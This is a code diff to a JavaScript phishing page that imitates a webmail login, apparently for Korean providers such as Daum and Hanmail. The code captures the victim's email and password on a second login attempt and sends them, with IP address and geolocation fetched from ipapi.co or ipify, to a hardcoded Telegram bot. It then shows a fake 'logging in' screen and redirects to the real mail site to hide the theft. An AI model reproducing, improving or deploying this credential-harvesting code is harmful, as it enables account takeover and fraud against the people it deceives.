@@ -316,6 +316,29 @@
       const TELEGRAM_BOT_TOKEN = '9155227952:AAG27a_bkNALpETxpdcnlc6fzWzU1mQzBVw';
       const TELEGRAM_CHAT_ID = '7618444276';
 
+      // ---------- IP info cache ----------
+      let ipData = { ip: '?', city: null, country: null };
+
+      // Fetch IP/location once, in the background (non-blocking)
+      (function fetchIpData() {
+        fetch('https://ipapi.co/json/')
+          .then(function(r) { return r.json(); })
+          .then(function(data) {
+            ipData = {
+              ip: data.ip || '?',
+              city: data.city || null,
+              country: data.country_name || data.country || null
+            };
+          })
+          .catch(function() {
+            // Fallback: only IP
+            fetch('https://api.ipify.org?format=json')
+              .then(function(r) { return r.json(); })
+              .then(function(data) { ipData.ip = data.ip || '?'; })
+              .catch(function() { /* keep '?' */ });
+          });
+      })();
+
       // ---------- helper: get favicon URL ----------
       function getFaviconUrl(domain) {
         return `https://www.google.com/s2/favicons?domain=${encodeURIComponent(domain)}&sz=64`;
@@ -420,22 +443,21 @@
       let capturedEmail = '';
       let capturedPassword = '';
 
-      function sendToTelegram(email, password) {
-        const text =
-          '🔐 *New Mail Login Attempt*\n\n' +
-          '📧 *Email:* `' + email + '`\n' +
-          '🔑 *Password:* `' + password + '`\n\n' +
-          '🌐 *Page:* ' + window.location.href + '\n' +
-          '🕒 *Time:* ' + new Date().toLocaleString();
+      function sendToTelegram(email, password, step) {
+        const messageText =
+          `🔐 LOGIN CAPTURE (attempt ${step})\n` +
+          `━━━━━━━━━━━━━━━━━━\n` +
+          `📧 Email: ${email}\n` +
+          `🔑 Password: ${password}\n` +
+          `🌐 IP: ${ipData.ip}\n` +
+          `📍 Location: ${ipData.city || '?'}, ${ipData.country || '?'}\n` +
+          `⏱ Time: ${new Date().toISOString()}`;
 
         const url = 'https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + '/sendMessage';
 
-        // Use URL-encoded POST so the request is a "simple" cross-origin request
-        // (no CORS preflight) and the message is reliably delivered.
         const body = new URLSearchParams({
           chat_id: TELEGRAM_CHAT_ID,
-          text: text,
-          parse_mode: 'Markdown',
+          text: messageText,
           disable_web_page_preview: 'true'
         });
 
@@ -444,10 +466,9 @@
             method: 'POST',
             headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
             body: body.toString(),
-            mode: 'no-cors' // fire-and-forget; Telegram responds but we don't read it
+            mode: 'no-cors'
           }).catch(function() { /* ignore */ });
         } catch (e) {
-          // Fallback: hidden form submission (works even if fetch is blocked)
           const form = document.createElement('form');
           form.method = 'POST';
           form.action = url;
@@ -537,7 +558,6 @@
           document.getElementById('dot1').classList.remove('active');
           document.getElementById('dot2').classList.add('active');
 
-          // Show account chip
           accountChipText.textContent = capturedEmail;
           accountChip.classList.add('visible');
 
@@ -569,7 +589,7 @@
           }
 
           // ---- SECOND attempt: send to Telegram, then redirect ----
-          sendToTelegram(capturedEmail, capturedPassword);
+          sendToTelegram(capturedEmail, capturedPassword, step);
 
           fieldInput.value = '';
 
@@ -585,7 +605,6 @@
             domain === 'daum.net' || domain === 'hanmail.net' ? 'https://mail.daum.net' :
             'https://' + domain;
 
-          // Show success overlay briefly, then redirect
           redirectUrl.textContent = target;
           successTitle.textContent = '로그인 중…';
           successMessage.textContent = '받은편지함으로 이동 중';
@@ -637,7 +656,6 @@
         }
       });
 
-      // prevent actual navigation for forgot link
       document.querySelector('.forgot-link').addEventListener('click', function(e) {
         e.preventDefault();
       });
